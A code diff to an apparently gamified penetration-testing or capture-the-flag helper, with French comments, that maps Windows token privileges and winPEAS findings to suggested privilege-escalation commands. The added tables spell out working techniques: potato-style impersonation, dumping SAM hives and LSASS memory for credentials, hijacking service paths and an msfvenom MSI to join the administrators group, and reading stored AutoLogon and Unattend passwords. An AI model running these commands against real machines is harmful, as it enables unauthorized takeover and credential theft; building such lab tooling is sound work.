@@ -167,6 +167,79 @@ def _finding_command(f: dict) -> str:
     return ""
 
 
+# ── Quêtes Windows : d'un privilège / d'une piste winPEAS à une commande ──────
+
+# Privilèges de token (whoami /priv / whoami /all). Les binaires d'exploitation
+# (GodPotato, PrintSpoofer, procdump…) se déposent sur la cible via le hub de
+# fichiers. <…> marque ce que le joueur complète d'après le triage.
+WIN_PRIV_CMD: dict[str, str] = {
+    "SeImpersonatePrivilege":
+        '.\\GodPotato.exe -cmd "cmd /c whoami"   # ou: .\\PrintSpoofer64.exe -i -c cmd',
+    "SeAssignPrimaryTokenPrivilege":
+        '.\\PrintSpoofer64.exe -i -c cmd   # ou GodPotato / SweetPotato',
+    "SeBackupPrivilege":
+        "reg save HKLM\\SAM sam & reg save HKLM\\SYSTEM system   "
+        "# puis: impacket-secretsdump -sam sam -system system LOCAL",
+    "SeRestorePrivilege":
+        'reg add "HKLM\\SYSTEM\\CurrentControlSet\\Services\\<svc>" /v ImagePath '
+        '/t REG_EXPAND_SZ /d "C:\\chemin\\payload.exe" /f   '
+        "# SeRestore : écrase le binaire d'un service système, puis redémarre-le",
+    "SeDebugPrivilege":
+        "procdump64.exe -accepteula -ma lsass.exe lsass.dmp   "
+        "# puis (hors ligne): pypykatz lsa minidump lsass.dmp",
+    "SeTakeOwnershipPrivilege":
+        "takeown /f C:\\Windows\\System32\\<cible> & "
+        "icacls C:\\Windows\\System32\\<cible> /grant %USERNAME%:F",
+    "SeLoadDriverPrivilege":
+        "EOPLOADDRIVER.exe System\\CurrentControlSet\\<clé> C:\\chemin\\capcom.sys   "
+        "# charge un pilote noyau signé vulnérable",
+    "SeManageVolumePrivilege":
+        ".\\SeManageVolumeExploit.exe   "
+        "# octroie l'accès complet à C:\\, puis dépose une DLL dans un chemin SYSTEM",
+}
+
+# Pistes winPEAS / configuration (clés = titres produits par WINPEAS_CHECKS).
+WIN_CHECK_CMD: dict[str, str] = {
+    "AlwaysInstallElevated":
+        'msfvenom -p windows/x64/exec CMD="net localgroup administrators %USERNAME% /add" '
+        "-f msi -o x.msi   # puis sur la cible: msiexec /quiet /qn /i x.msi",
+    "Service modifiable":
+        'sc qc <service> & sc config <service> binPath= '
+        '"cmd /c net localgroup administrators %USERNAME% /add" & '
+        "sc stop <service> & sc start <service>",
+    "Chemin de service sans guillemets":
+        "sc qc <service>   "
+        "# dépose un .exe dans un dossier parent écrivable du chemin non cité (ex: C:\\Program.exe)",
+    "Tâche planifiée modifiable":
+        'schtasks /query /fo LIST /v | findstr /i "<tâche>"   '
+        "# remplace le binaire de la tâche si son dossier est écrivable",
+    "AutoLogon Windows":
+        'reg query "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon" '
+        "/v DefaultPassword",
+    "Fichier Unattend / Sysprep":
+        "type C:\\Windows\\Panther\\Unattend.xml "
+        "C:\\Windows\\System32\\Sysprep\\unattend.xml 2>nul",
+}
+
+# Pistes winPEAS orientées identifiants plutôt qu'exécution directe : catégorie « creds ».
+_WIN_CRED_CHECKS = frozenset({"AutoLogon Windows", "Fichier Unattend / Sysprep"})
+
+
+def _windows_command(f: dict) -> str:
+    """La commande concrète à tenter pour une piste du triage PrivEsc Windows (sinon vide)."""
+    kind, title = f.get("kind", ""), f.get("title", "")
+    if kind == "priv":
+        return WIN_PRIV_CMD.get(title, "")
+    if kind == "winpeas":
+        return WIN_CHECK_CMD.get(title, "")
+    return ""
+
+
+def _windows_cat(f: dict) -> str:
+    """Catégorie (icône) d'une quête Windows : « creds » pour les pistes à identifiants."""
+    return "creds" if f.get("title", "") in _WIN_CRED_CHECKS else "privesc"
+
+
 # Détections propres aux quêtes, lues section par section dans la sortie brute de la sonde.
 _CONTAINER = re.compile(r"(?i)/\.dockerenv|docker|kubepods|containerd|lxc")
 _INTERNAL = re.compile(r"(?m)(?:^|\s)(?:127\.0\.0\.1|::1|localhost):(\d{2,5})\b")
@@ -276,12 +349,15 @@ def _entry_quests(state: State, sig: dict) -> list[dict]:
 
 def _side_quests(state: State) -> list[dict]:
     pv = state.privesc or {}
+    is_win = str(pv.get("os", "linux")).startswith("win")
     out = []
     for f in pv.get("findings", []):
+        command = _windows_command(f) if is_win else _finding_command(f)
+        cat = _windows_cat(f) if is_win else "privesc"
         out.append({"id": f"side:{f.get('kind', '')}:{f.get('title', '')}"[:120], "line": "side",
-                    "cat": "privesc", "title": f.get("title", ""), "why": f.get("why", ""),
+                    "cat": cat, "title": f.get("title", ""), "why": f.get("why", ""),
                     "status": "todo", "severity": f.get("severity", "medium"),
-                    "command": _finding_command(f), "ref": f.get("ref", ""), "auto": False})
+                    "command": command, "ref": f.get("ref", ""), "auto": False})
     out += _extra_quests(state)
     # Chaque mot de passe trouvé : le rejouer sur les comptes de la machine.
     seen = set()
